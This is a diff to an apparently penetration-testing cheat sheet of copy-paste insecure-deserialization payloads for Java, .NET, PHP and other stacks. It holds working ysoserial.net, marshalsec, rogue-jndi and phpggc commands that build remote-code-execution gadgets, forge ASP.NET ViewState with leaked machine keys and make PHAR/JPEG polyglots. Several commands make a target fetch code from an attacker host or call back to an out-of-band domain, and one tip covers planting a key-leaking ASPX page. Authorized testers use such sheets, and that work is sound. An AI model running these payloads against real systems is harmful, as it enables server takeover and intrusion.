@@ -10,10 +10,14 @@ Exhaustive, copy-paste set per language/stack. Authorized testing only. **Always
 Java raw          AC ED 00 05              Java base64   rO0AB...
 Java gzip+b64     H4sIA...                 .NET BinFmt   AAEAAAD/////  (b64 AAEAAAD/////AQAAAA)
 .NET ViewState    __VIEWSTATE=/wE...       .NET Json.NET {"$type":"System...","$values":[...]}
+                  (/wE = FF 01 header of an UNENCRYPTED ViewState; a MAC may still be appended; encrypted = no /wE)
+React RSC Flight  POST + next-action / rsc-action-id header, body with "$@" / "$1:" references (CVE-2025-55182)
 PHP serialize     O:4:"User":2:{...}  a:2:{...}  s:5:"admin";
 PHP phar          stub ... ends "GBMB"     Python pickle \x80\x04... (b64 gASV / gAN / gAR)
 Ruby Marshal      \x04\x08... (b64 BAh...) Node node-serialize {"x":"_$$ND_FUNC$$_function(){...}()"}
 YAML any-lang     !!python/object  !ruby/object  !!com.example...  (tag = instantiation)
+                  (Java: SnakeYAML >= 2.0 blocks global tags by default, so !!com.example works only on < 2.0
+                   or where the app re-enables them)
 ```
 Look in: cookies/session, `__VIEWSTATE`/`__EVENTVALIDATION`, hidden fields, `Authorization`/custom/`X-*` headers, API JSON with `$type`/`@type`/`rce`, RMI/JMX/T3/IIOP ports, JMS/AMQP brokers, and any import/restore/cache/model-load feature.
 
@@ -65,9 +69,12 @@ java -jar ysoserial.jar CommonsCollections6 'id' | xxd -p | tr -d '\n'          
 ### JNDI / LDAP / RMI sinks (Log4Shell-class, fastjson `JdbcRowSetImpl`, JNDI lookups)
 
 ```bash
-# rogue LDAP referral server serving a LOCAL gadget (works when remote-codebase trustURLCodebase=false)
-java -cp marshalsec.jar marshalsec.jndi.LDAPRefServer "http://<you>:8000/#Exploit" 1389
+# marshalsec: REMOTE-codebase reference (target fetches Exploit.class from http://<you>:8000/) — only
+# works while trustURLCodebase is true. README syntax: (LDAP|RMI)RefServer <codebase>#<class> [<port>]
+java -cp marshalsec-<ver>-SNAPSHOT-all.jar marshalsec.jndi.LDAPRefServer "http://<you>:8000/#Exploit" 1389
 # then inject a payload whose lookup() points at ldap://<you>:1389/Exploit
+# rogue-jndi: LOCAL-factory references for hardened JDKs (Tomcat BeanFactory+ELProcessor, Groovy, WebSphere)
+java -jar RogueJndi-1.1.jar --command "nslookup <id>.oast.site" --hostname "<you>"   # then ldap://<you>:1389/o=tomcat
 # Prefer local-classpath gadgets (Tomcat BeanFactory/ELProcessor, Groovy, C3P0) over remote codebase,
 # which recent JDKs block by default (com.sun.jndi.*.object.trustURLCodebase=false).
 ```
@@ -77,10 +84,12 @@ java -cp marshalsec.jar marshalsec.jndi.LDAPRefServer "http://<you>:8000/#Exploi
 ## 4. .NET — formatter × gadget grid (ysoserial.net)
 
 ```bash
-# BinaryFormatter / LosFormatter / SoapFormatter / NetDataContractSerializer / ObjectStateFormatter
+# BinaryFormatter / LosFormatter / SoapFormatter / NetDataContractSerializer
+# (the README's gadget list names LosFormatter for ViewState-style sinks; ObjectStateFormatter appears only
+#  for a few gadgets such as ObjRef — use -f LosFormatter, which wraps ObjectStateFormatter)
 ysoserial.exe -f BinaryFormatter -g TypeConfuseDelegate        -c "nslookup <id>.oast.site" -o base64
 ysoserial.exe -f LosFormatter    -g TextFormattingRunProperties -c "cmd /c whoami"            -o base64
-ysoserial.exe -f ObjectStateFormatter -g TypeConfuseDelegate   -c "nslookup <id>.oast.site" -o base64
+ysoserial.exe -f LosFormatter    -g TypeConfuseDelegate        -c "nslookup <id>.oast.site" -o base64
 # Json.NET with TypeNameHandling != None (Friday-the-13th JSON Attacks)
 ysoserial.exe -f Json.Net        -g ObjectDataProvider          -c "nslookup <id>.oast.site" -o raw
 # other gadgets: WindowsIdentity, PSObject, DataSet, RolePrincipal, ClaimsIdentity, ActivitySurrogate*
@@ -88,6 +97,12 @@ ysoserial.exe -f Json.Net        -g ObjectDataProvider          -c "nslookup <id
 
 ### ViewState RCE (requires the machineKey)
 
+Step one is a known-key check, not a gadget. Microsoft (2025-02-06) counted 3,000+ publicly disclosed machine keys:
+```bash
+badsecrets <viewstate> <generator> https://target.example/page.aspx   # URL needed for .NET 4.5 / IsolateApps derivation
+badsecrets --url https://target.example/page.aspx
+```
+Only with a key match and RoE approval, forge a DNS-only payload:
 ```bash
 ysoserial.exe -p ViewState -g TextFormattingRunProperties -c "nslookup <id>.oast.site" \
   --generator=<__VIEWSTATEGENERATOR> \
@@ -95,6 +110,7 @@ ysoserial.exe -p ViewState -g TextFormattingRunProperties -c "nslookup <id>.oast
   --decryptionkey=<hex> --decryptionalg=AES
 # Harvest keys from: web.config disclosure/LFI, a dropped "key-leaker" ASPX (ToolShell pattern),
 # or known sample/default machineKeys (Sitecore CVE-2025-53690). Then POST as __VIEWSTATE.
+# No __VIEWSTATEGENERATOR? add --path=/app/page.aspx --apppath=/app ; .NET 4.0 legacy algorithm: --islegacy
 ```
 SharePoint ToolShell (CVE-2025-53770/53771): auth-bypass to `ToolPane.aspx` → drop ASPX that prints the machineKey → forge a ViewState payload with ysoserial.net.
 
@@ -110,10 +126,12 @@ phpggc Monolog/RCE1 system 'id' -b           # base64 output
 phpggc WordPress/RCE1 ... / Drupal/... / Guzzle/... / ThinkPHP/... / Yii2/...
 # fast-path "function/parameter" generic POP when a __destruct/__wakeup reaches call_user_func
 ```
-### phar:// (no `unserialize()` call needed)
-Phar metadata is deserialized by any filesystem function touching a `phar://` path (`file_exists`, `fopen`, `getimagesize`, `md5_file`, `is_file`, `stat`, `file`, `copy`).
+### phar:// (no `unserialize()` call needed — PHP <= 7.x only)
+On PHP 7.x and earlier, Phar metadata is deserialized by any filesystem function touching a `phar://` path (`file_exists`, `fopen`, `getimagesize`, `md5_file`, `is_file`, `stat`, `file`, `copy`). **PHP 8.0+ no longer unserializes Phar metadata automatically** (PHP 8.0 UPGRADING, RFC phar_stop_autoloading_metadata); there a sink needs an explicit `Phar::getMetadata()` / `PharFileInfo::getMetadata()` call on the attacker's archive.
 ```bash
-phpggc --phar phar -o evil.phar -pj jpeg Monolog/RCE1 system id   # JPEG-prefixed polyglot
+phpggc -p phar -o evil.phar Monolog/RCE1 system id                    # plain PHAR (also -p tar / -p zip)
+phpggc -pj /path/to/real.jpg -o evil.jpg -f Monolog/RCE1 system id    # JPEG/PHAR polyglot; -f = fast destruct
+phpggc Monolog/RCE1 --test-payload                                    # check the chain against a local vendor dir
 # upload as evil.jpg, then trigger e.g. getimagesize("phar://.../evil.jpg") via a thumbnail/preview feature
 ```
 
